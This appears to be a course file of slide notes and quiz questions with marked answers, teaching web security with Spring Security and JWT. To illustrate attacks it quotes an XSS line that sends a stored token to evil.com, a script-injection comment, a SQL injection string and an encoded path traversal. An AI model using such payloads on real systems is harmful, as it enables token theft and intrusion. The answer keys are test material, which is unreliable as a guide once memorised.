@@ -1,0 +1,399 @@
+@1 Software Security
+@2
+E: The chapter has two halves: the ideas (who are you, what may you do, how do attackers trick browsers) and the practice of protecting a Spring API.
+@3
+E: Authentication answers one question: **who are you?** The word *principal* is used because the caller may be a program, not a person.
+X: Showing your ID at the exam door is authentication. Typing a username and password is the same thing online.
+Q: Why do we say "principal" rather than "user"?
+= The caller may be another program | A service calling your API also has to prove its identity, although no person is involved.
+- The caller has administrator rights
+- The caller has not logged in so far
+- The caller is the head of the system
+@4
+E: HTTP forgets you after every request. Instead of sending your password each time, you prove yourself once and get a random token that stands for "already checked".
+X: Like a wristband at an event: your ticket is checked once at the gate, and after that you only show the wristband.
+Q: Why use a session token rather than sending the password with each request?
+= Checking the password each time costs more work | Password checks are slow on purpose. A token is quick to look up, and the password travels less often.
+- HTTP does not allow a password in a request
+- A session token never expires, unlike a password
+- The server isn't able to store any passwords
+@5
+E: The browser attaches cookies by itself. That makes staying logged in easy, and it is also exactly what CSRF abuses later on.
+X: You close the tab and come back tomorrow, still logged in, because the cookie was kept.
+@6
+E: Filters stand in a row in front of your controller, like security checks at an airport. If one says no, the request never reaches your code.
+X: A request without a login gets 401 from the filter. `ProductController` never even knows that it came.
+@7
+E: Authorization answers the second question: **what are you allowed to do?** It can come only after the system knows who you are.
+X: A student and an instructor both log in successfully. Only the instructor may change grades.
+*: Authe**n**tication = ide**n**tity. Autho**r**ization = **r**ights.
+Q: A logged-in customer opens the admin page and is refused. Which step refused them?
+= Authorization | Their identity was already proven. What is missing is the role.
+- Authentication
+- Basic login
+- Cookie storage
+@8
+E: `**` matches everything below that path. Each line says which role is needed for which group of URLs.
+X: `/admin/users` and `/admin/settings/mail` both match `/admin/**`, so both need ADMIN.
+!: Rules are checked from top to bottom and the first match wins, so put the specific ones before the general ones.
+Q: Rules: `/admin/**` needs ADMIN, `/products/**` needs PRODUCT_OWNER. Who can open `/admin/products`?
+= A user with the ADMIN role | The path starts with /admin/, so the first rule applies. The word "products" later in the path doesn't matter.
+- A user with the PRODUCT_OWNER role
+- Any user who has logged in
+- Any visitor, logged in or not
+@9
+E: An origin is the **protocol + domain + port**. If any of the three differs, it is another origin, and scripts can't read across.
+X: `https://bank.com` and `http://bank.com` are different origins (protocol), and so are `localhost:3000` and `localhost:8080` (port).
+!: SOP blocks **reading the response**, not sending the request. That gap is what makes CSRF possible.
+@10
+E: Follow the four steps: the evil tab sends a request, the bank answers as usual, but the browser refuses to hand the answer to the evil script.
+X: The user is protected only because the *browser* applies the rule. That is why the slide warns about untrusted browsers.
+@11
+E: SOP is sometimes too strict, for example when your own front end and API have different addresses. CORS lets the **server** name the origins that may read its answers.
+X: A React app on `localhost:3000` calls an API on `localhost:8080`: `@CrossOrigin(origins = "http://localhost:3000")`.
+!: CORS doesn't add protection, it **loosens** it. A bare `@CrossOrigin` opens the API to every website.
+Q: Who decides which origins are allowed, and who enforces the decision?
+= The server decides and the browser enforces | The server sends the Access-Control-Allow-Origin header. The browser reads it and blocks or allows the script.
+- The browser decides and the server enforces
+- The user decides and the browser enforces
+- The script decides and the server enforces
+@12
+E: Two attacks follow. CSRF abuses the *trust a site has in your browser*. XSS abuses the *trust you have in a site*.
+@13
+E: The browser asks first with an OPTIONS request: "may evil.com call you?" The answer names only app.company.com, so the real request isn't sent.
+X: You can watch this in the browser's Network tab: an `OPTIONS` line appears just before the real call.
+!: Simple requests, such as a plain GET or an HTML form POST, are sent **without** a preflight. The script still can't read the answer.
+Q: Which HTTP method does a preflight request use?
+= OPTIONS | It only asks what is allowed. The real GET, PUT or DELETE follows if the answer is yes.
+- HEAD
+- TRACE
+- CONNECT
+@14
+E: You are logged into your bank. Another site makes your browser send a transfer, your cookie goes along, and the bank thinks that it was you.
+X: The defence is a secret value in the bank's own page. The evil page can't read it because of SOP, so its fake form lacks it.
+Q: Why can't the attacker simply include the CSRF token in the forged form?
+= SOP stops their page from reading it | The token is inside the bank's page, which another origin can't read, and it isn't attached automatically.
+- The token is encrypted by the browser
+- The token is stored in the user's password
+- The token works only on the user's phone
+@15 Cross-Site Request Forgery CSRF (2)
+E: Step 1: the hidden form submits itself. Step 2: the browser adds the session cookie but has no token to add. Step 3: the bank sees that the token is missing and refuses.
+X: The victim clicked nothing. Visiting the page was enough, which is why user care alone isn't a defence.
+@16
+E: In XSS the attacker's script runs **inside the trusted site**, so it can do what that page can do: read tokens, send requests, change what you see.
+X: A comment `<script>steal()</script>` is saved. If the page prints it as is, it runs for every reader. Escaped, it appears as harmless text.
+*: CSRF: from another site, sends blindly. XSS: inside your site, reads and sends.
+@17
+E: Your roadmap for the rest: basics, choosing an option, then a REST API secured with JWT.
+@18
+E: Adding one dependency already locks everything. You then open only what should be open.
+@19
+E: Three separate gaps: who may see it (public), who is asking (anonymous), and tricks through the browser (unprotected).
+X: In the Chapter 6 API, anyone who knows the address could send `DELETE /v1/products/1`.
+Q: Your API can't tell who sent a request. Which of the three problems is that?
+= Anonymous content | Without an identity you can't decide what a caller may see or keep a record of them.
+- Public content
+- Unprotected content
+- Cached content
+@20
+E: "It's only on our internal network" isn't enough. With **SSRF** an attacker makes one of your *own servers* send the request from inside.
+X: A site offers "import a picture from a URL". The attacker enters `http://internal-api/v1/employees`, and your server fetches it for them.
+@21
+E: If you don't know who is asking, "show me *my* orders" has no meaning. Identity comes first.
+@22
+E: The three attacks differ in where the attacker stands. CSRF: on another site. MITM: on the network between you and the server. XSS: inside the page itself.
+X: Public Wi-Fi without HTTPS is the classic place for MITM.
+Q: An attacker on café Wi-Fi reads and changes traffic between a phone and an API. Which attack is this?
+= Man-in-the-middle | They sit between the two sides. HTTPS is the main defence.
+- Cross-site scripting
+- Cross-site request forgery
+- Clickjacking
+@23
+E: A 404 tells an attacker that nothing is there. By trying many names, they learn from the differences what does exist.
+X: `/admin` → 404 and `/backup` → 401: now they know that `/backup` is worth attacking.
+@24
+E: **Secure by default**: if you forget to configure something, you end up safe. **Least privilege**: give each person only what the job needs.
+X: A report tool needs to read the database, so its account gets read permission and no right to delete.
+Q: A new employee gets admin rights "just in case". Which principle is broken?
+= Least privilege | People should have only the access that their work requires.
+- Secure by default
+- Statelessness
+- Same Origin Policy
+@25
+E: You get all six from one dependency. The rest of this section takes them one by one.
+*: Login for all, secure headers, CSRF tokens, a default user, honest status codes, a firewall.
+@26 Secure Defaults: Authentication for All Requests
+E: Nothing is open by accident. Even an endpoint that a library added without telling you is locked.
+X: Spring Boot's own `/error` page also requires a login until you allow it.
+@27
+E: A **servlet** produces the response, a **filter** can stop or change the request on the way, and a **dispatch** is one trip through the filters.
+X: A failing request makes two trips: REQUEST and then ERROR. Both are checked.
+Q: In Spring terms, what is Spring Security made of?
+= A set of filters | Spring MVC is the single servlet behind them, and it reaches your controllers only if the filters agree.
+- A single servlet
+- A set of controllers
+- A database driver
+@28
+E: The filter runs before Spring even looks for a controller. It therefore answers 401 without knowing, or revealing, whether the page exists.
+@29
+E: If every unknown caller gets the same 401, the answers contain no information to compare.
+X: With Spring Security, `/admin`, `/index.jsp` and `/xyz123` all look the same to a stranger.
+@30 Secure Defaults: Secure Headers for All Requests
+E: Browsers save copies of responses. On a shared computer, the next person could find your data after you log out.
+X: With `Cache-Control: no-store`, pressing Back after logging out of a bank doesn't show your balance again.
+@31 Secure Headers for All Requests (2)
+E: Don't learn the header texts by heart first. Learn which attack each one stops.
+X: nosniff → a file pretending to be another type. X-Frame-Options → clickjacking. Cache-Control → leftover copies. HSTS → plain HTTP.
+!: The slide lists more than the current defaults. Content-Security-Policy is **not** added unless you configure it, and recent versions send `X-XSS-Protection: 0`, because that browser filter was dropped.
+Q: Which header stops your page from being shown inside another site's frame?
+= X-Frame-Options | It defends against clickjacking. The others concern file types, HTTPS and stored copies.
+- X-Content-Type-Options
+- Strict-Transport-Security
+- Cache-Control
+@32
+E: "Sniffing" is the browser guessing what a file is from its content. An attacker can use that guess.
+X: A profile picture that really contains JavaScript stays a broken picture, instead of being run.
+@33
+E: `nosniff` means: believe the label, not the content. If the server says text, it is treated as text.
+Q: A server sends `Content-Type: text/plain` with nosniff, but the file contains JavaScript. What does the browser do?
+= Treats it as plain text | It trusts the declared type and doesn't guess from the content.
+- Runs it as a script
+- Asks the user what to do
+- Sends it back to the server
+@34 Secure Headers: Clickjacking
+E: In clickjacking you see one page but click on another that lies invisibly on top of it or underneath.
+X: You press "Win a prize", and the invisible button there is your bank's "Confirm transfer".
+@35
+E: **HSTS** tells the browser: from now on, use only HTTPS with me. Later attempts over HTTP are changed before they leave the computer.
+!: You won't see this header when testing on `http://localhost`, because it is sent only over HTTPS.
+Q: What does Strict-Transport-Security make the browser do?
+= Use HTTPS for later requests to the site | The browser upgrades HTTP addresses itself, so an attacker on the network can't read them.
+- Encrypt the cookies that it has stored
+- Block scripts that come from another site
+- Ask for the password before each request
+@36 Secure Defaults: CSRF Mitigation for Requests With Side-Effects
+E: The "image" is really a transfer command. The browser loads images without asking, and it sends your cookies along.
+!: An image is loaded with GET, and Spring's CSRF protection covers POST, PUT and DELETE. So never let a GET request change data.
+Q: Why are POST, PUT and DELETE protected against CSRF, but GET is not?
+= GET should only read and change nothing | A forged read is harmless, because SOP hides the answer. Forged writes do the damage.
+- GET requests never carry any cookies
+- GET requests are always encrypted
+- GET requests can't be sent by other sites
+@37 Secure Defaults: HTTP Basic With a Default User
+E: A fixed default password such as "admin" would be the first thing attackers try. A random one per start-up is useless to them.
+X: The username is `user`. The password is in the start-up log, after "Using generated security password".
+@38 Secure Defaults: RESTful Replies to Security Failures
+E: 401: I don't know who you are, so log in. 403: I know who you are, and you may not do this.
+X: Wrong password → 401. Correct password but no admin role on an admin URL → 403.
+!: The name "401 Unauthorized" is misleading: it is about **authentication**.
+@39 Secure Defaults: An Application Firewall
+E: Some requests are written strangely on purpose, to slip past checks. The firewall throws them out before anything reads them.
+X: `%252e%252e/` is `../` encoded twice: an attempt to climb out of the web folder.
+@40 Application: Basic security
+@41
+E: Read the diagram as a question and an answer. The login needs a user, so it asks `UserDetailsService` for one by name and gets back a `UserDetails` object.
+X: Today the answer comes from memory. Later in the chapter it comes from a database, and the interface stays the same.
+@42
+E: Two different things share a name. A **JavaBean** is a class that follows style rules. A **Spring bean** is any object that Spring creates and manages.
+X: Use `@Bean` on a method when you can't annotate the class itself, for instance because it comes from a library.
+Q: What does `@Bean` on a method tell Spring?
+= Manage the object this method returns | Spring calls the method, stores the result in the container and injects it where needed.
+- Run this method for each new request
+- Turn this method into a web endpoint
+- Make all of the fields in the class private
+@43
+E: Templates are HTML files that the server fills in before sending. Thymeleaf finds them in this folder by their name.
+@44
+E: `@Controller` returns the **name of a page**. `@RestController` returns **data** as JSON.
+X: `return "index";` shows index.html here. In a `@RestController` the browser would display the word index.
+Q: You change `@Controller` to `@RestController` here. What does a visit to `/` show?
+= The text "index" | A RestController writes the return value straight into the response body.
+- The index.html page
+- The login page
+- A 404 error page
+@45 Demo (1): without Spring Security
+E: The starting point: a plain web project, where anybody can read the invoices.
+@46
+E: The first dependency does the protecting. The second lets pages show or hide parts by login state, and the third helps with tests.
+!: `<scope>test</scope>` means that the library is available only when tests run. It isn't part of the finished application.
+@47 Demo (2): after adding Spring Security
+E: The same code with one more dependency now shows a sign-in page first. No Java line changed.
+@48 Add a SecurityConfig
+E: Read it as a sentence: everyone may see `/` and `/homepage`, everything else needs a login, the login page is ours, and everyone may log out.
+X: To open the help pages as well: `.requestMatchers("/", "/homepage", "/help/**").permitAll()`.
+!: Without `permitAll()` on the login page, visitors would need to log in to reach the login page.
+Q: With this configuration, what happens when a stranger opens `/dashboard`?
+= They are sent to the login page | It isn't in the permitAll list, so anyRequest().authenticated() applies and form login redirects them.
+- They see the dashboard page
+- They get a 404 Not Found error
+- They are sent to the homepage
+@49
+E: The annotation switches the security machinery on, and your `SecurityFilterChain` bean says how it should behave.
+@50
+E: After logging in, you land on the page you originally asked for, not always on the homepage.
+X: You open a link to `/dashboard`, log in, and arrive at `/dashboard`.
+@51
+E: The password is stored **hashed**. BCrypt turns it into a value that can't be turned back, and login compares hashes.
+X: `encode("pwd123")` gives a long string starting with `$2a$`. Run it twice and you get two different strings, because a random salt is added.
+!: An in-memory user in the source code is fine for a demo, never for a real system.
+Q: Why store a BCrypt hash instead of the password itself?
+= A stolen database doesn't reveal passwords | The hash can't be reversed, and the salt makes guessing slow for each user separately.
+- A hash takes less space than the password
+- A hash lets the server email the password back
+- A hash makes the login faster for the users
+@52
+E: You write only the form. The names `username` and `password` matter, because Spring's filter looks for exactly these.
+X: `/login?error` shows the red message and `/login?logout` shows the goodbye message. Both come from `th:if`.
+@53
+@54
+E: The same design as slide 41, but `UserDetailsService` now reads from `UserRepository`, and `UserPrincipal` translates our `User` for Spring.
+@55
+E: Our `User` doesn't look the way Spring expects. The adapter holds a `User` inside and offers the methods Spring wants.
+X: Like a travel plug: the wall socket and your charger stay the same, and the plug fits between them.
+Q: In this example, which class is the adapter?
+= UserPrincipal | It implements UserDetails, which Spring expects, and passes the calls on to the User it wraps.
+- User
+- UserDetails
+- UserRepository
+@56
+E: Spring only knows the `UserDetails` contract. Your `User` can have any fields you like, as long as the adapter can answer Spring's questions.
+@57 Basic authentication: before and after
+E: Before: the browser shows the data at once. After: every route asks for a login, with no change in the controller.
+@58
+E: After a successful login the server creates a session, and its id travels in a cookie, as described on slide 4.
+X: The generated password works only until the next restart.
+@59
+E: The hidden `_csrf` field is the token from slide 14. The browser sends it because it is in the form, not because it is a cookie.
+X: Open the login page, choose View Source and search for `_csrf` to see it.
+@60
+E: The login page, the logout button and the messages all come from Spring. Replace them when you want your own design.
+@61
+E: Correct username and password, and the POST is still refused, because the CSRF token is missing. The left picture shows the token being added.
+Q: GET works with your password in Postman, but POST is refused. What is the usual cause?
+= The CSRF token is missing | It is required for requests that change data. Send the token, or turn CSRF off for a stateless API.
+- The password has expired
+- The GET request used up the session
+- The server doesn't accept JSON
+@62
+E: As soon as you define your own `SecurityFilterChain`, Spring's default one is dropped. An empty one means **no protection at all**.
+!: This is the most dangerous step in the chapter. Start your own chain with `anyRequest().authenticated()`.
+@63
+E: For an API: no session, no login form, and credentials with each request. CSRF protection is switched off because no session cookie is used.
+!: The slide says a new session id is made for every request. `STATELESS` really means that Spring creates **no** session and never uses one.
+Q: Why is it reasonable to disable CSRF protection in this stateless API?
+= No session cookie is sent automatically | CSRF relies on the browser attaching a cookie on its own. Here every request must carry its credentials.
+- The API has no POST or DELETE methods
+- The browser blocks all calls to an API
+- The passwords are hashed with BCrypt
+@64 The filter chain with the Builder pattern
+E: The same configuration written as one chain. Each method returns the builder, so the next call can follow directly.
+@65
+E: With CSRF off, the username and password are enough for POST to work.
+!: Basic authentication sends the password in Base64, which anyone can decode. Use it only over HTTPS.
+@66
+E: You can define several users with `User.builder()`, each with their own roles, and hand them all to the in-memory manager.
+@67
+E: The repository gets one extra method. `@Query` holds the SQL, and `:username` is filled in from the parameter.
+X: Because the value is passed as a parameter, typing `' OR 1=1 --` as a username is treated as text. That prevents SQL injection.
+@68 A UserDetailsService that uses the database
+E: Two steps: find the user, or throw `UsernameNotFoundException`; then wrap the result in a `UserPrincipal`.
+@69
+E: `DaoAuthenticationProvider` needs two things: a service that finds the user and an encoder that compares the password.
+Q: What are the two parts that `DaoAuthenticationProvider` is given here?
+= A UserDetailsService and a PasswordEncoder | One loads the stored user, and the other checks the typed password against the stored hash.
+- A UserRepository and a UserController
+- A CSRF token and a session cookie
+- A JwtService and a JwtFilter
+@70
+E: The request uses Basic authentication with `usera`, whose record now comes from the database. The answer is 200 with the list.
+@71 Authentication with JWT
+@72
+E: The server hands you a signed token at login and then forgets you. Each later request shows the token, and a filter checks it.
+X: Like a boarding pass: it carries your details and a mark that staff can verify, without calling the airline each time.
+@73
+E: The signature is what makes it trustworthy. Anyone can read the token, but only someone with the key can create a valid one.
+X: **HMAC**: one shared secret signs and verifies. **RSA/ECDSA**: the private key signs, and the public key can only verify.
+Q: Ten services must verify tokens, but only one may create them. Which signing fits?
+= RSA, a private and a public key | The other services receive the public key, which can verify but not sign. A shared HMAC secret would let all of them create tokens.
+- HMAC, one secret known to all ten
+- BCrypt, with a salt for each service
+- Base64, applied to the whole token
+@74
+E: Header: how it was signed. Payload: what it says. Signature: proof that nobody changed the first two.
+X: Change `"admin": false` to `true` in the payload and the signature no longer matches, so the server refuses the token.
+*: Order: **H**eader, **P**ayload, **S**ignature. Three parts, two dots.
+!: Header and payload are only Base64-encoded. Paste a token into jwt.io and you can read them.
+@75
+E: The password is used once, at login. After that only the token travels.
+@76
+E: The header is `Authorization: Bearer <token>`. "Bearer" means that whoever carries the token is accepted, so treat it like cash.
+X: Any server that has the key can check the token by itself, so you can add ten servers without sharing sessions.
+Q: Why does JWT scale well across many servers?
+= No server has to store the user's session | Each token carries what is needed to check it, so any server can handle any request.
+- Every server keeps a copy of all sessions
+- The token is smaller than a session cookie
+- The browser checks the token for the server
+@77
+E: The `AuthenticationManager` passes the request to a provider that understands this kind of login. You can add other providers later.
+@78
+E: Three artifacts: the API you write code against, the implementation, and Jackson for JSON. The last two are `runtime`, so your code can't depend on them directly.
+@79
+E: All token work goes into one class. Three public methods: create, validate, read the username. The private ones are helpers.
+@80
+E: Three claims go in: **subject** (who), **issued at** and **expiration**. Then it is signed and turned into a string.
+X: `60 * 60 * 1000` milliseconds is one hour.
+!: `60 * 60` alone would be 3.6 seconds, because the unit is milliseconds. A common bug.
+Q: You want the token to last 15 minutes. What do you add to the current time?
+= `15 * 60 * 1000` | 15 minutes × 60 seconds × 1000 milliseconds.
+- `15 * 60`
+- `15 * 1000`
+- `15 * 60 * 60 * 1000`
+@81
+E: The key is made fresh at each start and kept only in memory. After a restart the old tokens no longer verify, so everyone logs in again.
+!: The title says encode/decode, but this key **signs and verifies**. It hides nothing. With several servers, each would have its own key, so real systems load a shared one from configuration.
+@82
+E: A token is accepted when three things hold: the signature is right, the name matches the user, and it hasn't expired.
+X: The signature check hides inside `parseSignedClaims`: it throws an exception if anyone has altered the token.
+Q: Which line actually detects a forged token?
+= `parseSignedClaims(token)` | It verifies the signature with the key before giving back any claims. The other checks trust its result.
+- `isTokenExpired(token)`
+- `extractExpiration(token)`
+- `username.equals(...)`
+@83
+E: `addFilterBefore` puts our filter ahead of the password one. With a valid token, the user is already known when the next filter runs.
+X: `register` and `login` stay open. Otherwise nobody could ever get their first token.
+@84
+E: The filter in four steps: read the header, take out the token, load and check the user, record the user in the `SecurityContext`. Then pass the request on.
+X: `substring(7)` skips "Bearer " with its space: six letters plus one.
+!: `filterChain.doFilter` runs in **every** case. Without a valid token the user simply stays unknown, and a later filter answers 401.
+Q: What does the filter do if the request has no `Authorization` header?
+= Passes the request on without a user | Later filters decide. Open pages such as login still work, and protected ones get a 401.
+- Returns a 404 error to the client
+- Creates a new token for the visitor
+- Stops the server and logs an error
+@85
+E: Register hashes the password before saving it and blanks it before answering. Login sends back only the token.
+X: The 12 is BCrypt's strength: each step up doubles the work, for you and for an attacker.
+@86
+E: The `AuthenticationManager` checks the password. Only if that works is a token created.
+!: A wrong password makes `authenticate` **throw**, so `return "Failed"` is hardly ever reached.
+@87 Accessing the API without a token or basic auth
+E: No credentials, so 401. The filter chain stopped the request before the controller.
+@88
+E: The same request with a Bearer token gets 200 and the data. No username or password was sent.
+@89
+E: `localStorage` is easy to use, but every script on the page can read it, including a bad one.
+X: One injected line, `fetch('https://evil.com?t=' + localStorage.getItem('jwt_token'))`, sends your token away.
+@90 The client using the Token (HttpOnly cookie)
+E: An **HttpOnly** cookie can't be read by scripts, so it can't be stolen that way. But the browser sends it automatically, so CSRF is back, and `SameSite` is needed.
+!: "Immune to XSS" goes too far. A bad script can't *read* the cookie, but it can still send requests from your page while you are there.
+*: localStorage → worry about XSS. Cookie → worry about CSRF.
+Q: Which cookie setting is mainly there to stop CSRF?
+= SameSite | It keeps the browser from sending the cookie with requests that start on another site.
+- HttpOnly
+- Secure
+- MaxAge
+@91
+E: Two sentences to remember: a JWT is **signed, not encrypted**, and a stolen one works until it expires. So keep secrets out and lifetimes short.
+X: Fine in a payload: user id, role, expiry. Never: password, national ID, card number.
+@92 End
